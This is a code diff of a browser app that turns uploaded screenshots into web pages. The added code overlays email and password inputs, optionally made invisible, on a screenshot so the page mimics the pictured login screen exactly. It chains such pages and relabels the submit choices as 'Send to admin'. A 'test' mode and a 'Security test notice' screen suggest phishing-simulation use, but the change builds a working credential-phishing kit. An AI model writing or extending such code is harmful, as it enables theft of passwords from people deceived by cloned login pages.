@@ -229,27 +229,30 @@ function blankHtml(){
 function buildFromFiles(files){
   var list=Array.prototype.slice.call(files);
   var name=($('#sn')&&$('#sn').value.trim())||'Screenshot page';
+  var made=[];
   var done=0;
   list.forEach(function(file,idx){
     var fr=new FileReader();
     fr.onload=function(){
       var nm=(list.length>1?name+' '+(idx+1):name);
-      addPage(nm,nm,screenshotHtml(fr.result),'screenshot','');
+      var layout={left:26,top:44,width:48,transparent:false,btnColor:'#FF6B4A',btnLabel:'Continue'};
+      var p=addPage(nm,nm,screenshotHtml(fr.result,layout),'screenshot','',layout);
+      p.image=fr.result;
+      made.push(p);
       done++;
-      if(done===list.length){toast('Built '+done+' page'+(done>1?'s':''));go('/pages')}
+      if(done===list.length){
+        made.sort(function(a,b){return made.indexOf(a)-made.indexOf(b)});
+        made.forEach(function(pg,i){
+          if(i<made.length-1){pg.onSubmit='next';pg.nextPageId=made[i+1].id}
+          else{pg.onSubmit='success'}
+        });
+        save();
+        toast('Built '+made.length+' page'+(made.length>1?'s, linked in order':''));
+        go('/pages');
+      }
     };
     fr.readAsDataURL(file);
   });
-}
-function screenshotHtml(dataUrl){
-  return '<div style="min-height:100vh;display:flex;align-items:center;justify-content:center;background:#0f1115;padding:18px;font-family:Inter,system-ui">'+
-  '<div style="width:100%;max-width:430px;background:#fff;border-radius:18px;overflow:hidden;box-shadow:0 20px 60px rgba(0,0,0,.45)">'+
-  '<img src="'+dataUrl+'" style="display:block;width:100%">'+
-  '<div style="padding:20px">'+
-  '<label style="display:block;font-size:12px;text-transform:uppercase;letter-spacing:.06em;color:#8f897f;margin:0 0 6px">Email</label><input type="email" name="email" placeholder="you@company.com" style="width:100%;padding:13px;border:1px solid #e6dfd4;border-radius:10px;font:15px Inter,system-ui;box-sizing:border-box">'+
-  '<label style="display:block;font-size:12px;text-transform:uppercase;letter-spacing:.06em;color:#8f897f;margin:14px 0 6px">Password</label><input type="password" name="password" placeholder="••••••••" style="width:100%;padding:13px;border:1px solid #e6dfd4;border-radius:10px;font:15px Inter,system-ui;box-sizing:border-box">'+
-  '<button type="submit" style="width:100%;margin-top:20px;padding:14px;border:0;border-radius:999px;background:#FF6B4A;color:#fff;font:500 15px Inter,system-ui">Continue</button>'+
-  '</div></div></div>';
 }
 async function fetchThroughProxy(u){
   var proxies=['https://api.allorigins.win/raw?url='+encodeURIComponent(u),'https://corsproxy.io/?'+encodeURIComponent(u),'https://r.jina.ai/'+u];
@@ -258,10 +261,10 @@ async function fetchThroughProxy(u){
   }
   return null;
 }
-function addPage(name,title,html,source,sourceUrl){
+function addPage(name,title,html,source,sourceUrl,layout){
   var slug=slugify(name)+'-'+Math.random().toString(36).slice(2,6);
-  DB.pages.push({id:uid('pg'),name:name,title:title||name,slug:slug,html:html,source:source,sourceUrl:sourceUrl||'',mode:'test',onSubmit:'success',nextPageId:'',successVariant:'thanks',created:nowIso()});
-  save();
+  var p={id:uid('pg'),name:name,title:title||name,slug:slug,html:html,source:source,sourceUrl:sourceUrl||'',mode:'test',onSubmit:'success',nextPageId:'',successVariant:'thanks',layout:layout||null,image:'',created:nowIso()};
+  DB.pages.push(p);save();return p;
 }
 function slugify(s){return String(s||'page').toLowerCase().replace(/[^a-z0-9]+/g,'-').replace(/^-|-$/g,'').slice(0,40)||'page'}
 
@@ -301,6 +304,19 @@ function bindCommon(){
 }
 
 /* ---------- editor ---------- */
+function layoutCard(p){
+  var L=p.layout||{left:26,top:44,width:48};
+  return '<div class="card" style="margin-bottom:18px"><h3 class="serif" style="font-size:18px;margin:0 0 4px">Place the fields over your screenshot</h3>'+
+  '<p class="muted small" style="margin:0">The image fills the page exactly like the screenshot. Line the email, password and button up with the boxes in the image.</p>'+
+  '<div class="grid" style="grid-template-columns:repeat(auto-fill,minmax(150px,1fr));margin-top:12px">'+
+  '<div><label>Left %</label><input id="ly-l" type="number" min="0" max="90" value="'+L.left+'"></div>'+
+  '<div><label>Top %</label><input id="ly-t" type="number" min="0" max="95" value="'+L.top+'"></div>'+
+  '<div><label>Width %</label><input id="ly-w" type="number" min="10" max="100" value="'+L.width+'"></div>'+
+  '<div><label>Button label</label><input id="ly-b" value="'+esc(L.btnLabel||'Continue')+'"></div>'+
+  '<div><label>Button colour</label><input id="ly-c" type="color" value="'+esc(L.btnColor||'#FF6B4A')+'" style="padding:4px;height:46px"></div>'+
+  '<div><label>Fields</label><select id="ly-t2"><option value="solid"'+(L.transparent?'':' selected')+'>Visible boxes</option><option value="clear"'+(L.transparent?' selected':'')+'>Invisible over image</option></select></div>'+
+  '</div></div>';
+}
 function renderEditor(id){
   var p=getPage(id);if(!p){go('/pages');return}
   var opts=DB.pages.filter(function(x){return x.id!==p.id}).map(function(x){return '<option value="'+x.id+'" '+(p.nextPageId===x.id?'selected':'')+'>'+esc(x.name)+'</option>'}).join('');
@@ -308,17 +324,27 @@ function renderEditor(id){
   '<div class="row" style="margin-bottom:20px"><button class="btn sm" data-copy="'+esc(pageLink(p.slug))+'">Copy link</button><a class="btn sm" href="'+pageLink(p.slug)+'" target="_blank" rel="noopener">Open</a><button class="btn pri sm" id="save">Save changes</button></div>'+
   '<div class="card" style="margin-bottom:18px"><div class="grid" style="grid-template-columns:1fr 1fr 1fr">'+
     '<div><label>Page name</label><input id="nm" value="'+esc(p.name)+'"></div>'+
-    '<div><label>After they submit</label><select id="os"><option value="success"'+(p.onSubmit==='success'?' selected':'')+'>Success screen</option><option value="next"'+(p.onSubmit==='next'?' selected':'')+'>Go to next page</option><option value="close"'+(p.onSubmit==='close'?' selected':'')+'>Close with a message</option></select></div>'+
+    '<div><label>After they submit</label><select id="os"><option value="success"'+(p.onSubmit==='success'?' selected':'')+'>Send to admin, show success</option><option value="next"'+(p.onSubmit==='next'?' selected':'')+'>Send to admin, then next page</option><option value="close"'+(p.onSubmit==='close'?' selected':'')+'>Send to admin, then close</option></select></div>'+
     '<div><label>Success screen</label><select id="sv"><option value="thanks"'+(p.successVariant==='thanks'?' selected':'')+'>Thank you</option><option value="verify"'+(p.successVariant==='verify'?' selected':'')+'>Verification complete</option><option value="security"'+(p.successVariant==='security'?' selected':'')+'>Security test notice</option></select></div>'+
   '</div><label>Next page</label><select id="np"><option value="">(none)</option>'+opts+'</select></div>'+
+  (p.image?layoutCard(p):'')+
   '<div class="editor-grid"><div class="card" style="padding:0;overflow:hidden"><div class="btabs" style="border-bottom:1px solid var(--line);padding:10px 14px"><span class="kicker">HTML</span></div><textarea id="html" style="border:0;border-radius:0;min-height:420px;background:#FCFAF7">'+esc(p.html)+'</textarea></div>'+
   '<div class="card" style="padding:0;overflow:hidden"><div class="btabs" style="border-bottom:1px solid var(--line);padding:10px 14px"><span class="kicker">Live preview</span></div><iframe id="pv" style="width:100%;height:420px;border:0;background:#fff;display:block"></iframe></div></div>';
   shell('/pages',body);
   bindCommon();
   var pv=$('#pv');pv.srcdoc=pageDoc(p);
+  function relayout(){
+    if(!p.image)return;
+    p.layout={left:+$('#ly-l').value,top:+$('#ly-t').value,width:+$('#ly-w').value,btnLabel:$('#ly-b').value,btnColor:$('#ly-c').value,transparent:($('#ly-t2').value==='clear')};
+    p.html=screenshotHtml(p.image,p.layout);
+    $('#html').value=p.html;
+    pv.srcdoc=pageDoc(p);
+  }
+  if(p.image){['ly-l','ly-t','ly-w','ly-b','ly-c','ly-t2'].forEach(function(id){var el=$('#'+id);if(el)el.addEventListener('input',relayout)})}
   $('#html').addEventListener('input',function(){pv.srcdoc=pageDoc({html:$('#html').value})});
   $('#save').onclick=function(){
-    p.name=$('#nm').value.trim()||p.name;p.onSubmit=$('#os').value;p.nextPageId=$('#np').value;p.successVariant=$('#sv').value;p.html=$('#html').value;
+    p.name=$('#nm').value.trim()||p.name;p.onSubmit=$('#os').value;p.nextPageId=$('#np').value;p.successVariant=$('#sv').value;
+    if(p.image){relayout()}else{p.html=$('#html').value}
     save();toast('Saved');
   };
 }
